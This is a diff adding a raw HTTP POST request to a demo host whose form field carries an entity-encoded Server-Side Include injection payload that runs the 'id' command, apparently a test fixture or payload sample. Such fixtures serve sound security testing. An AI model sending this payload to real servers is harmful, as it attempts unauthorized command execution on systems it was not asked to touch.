@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 43
+Connection: close
+
+q=&#x3C;!--#exec cmd=&#x22;id&#x22;--&#x3E;
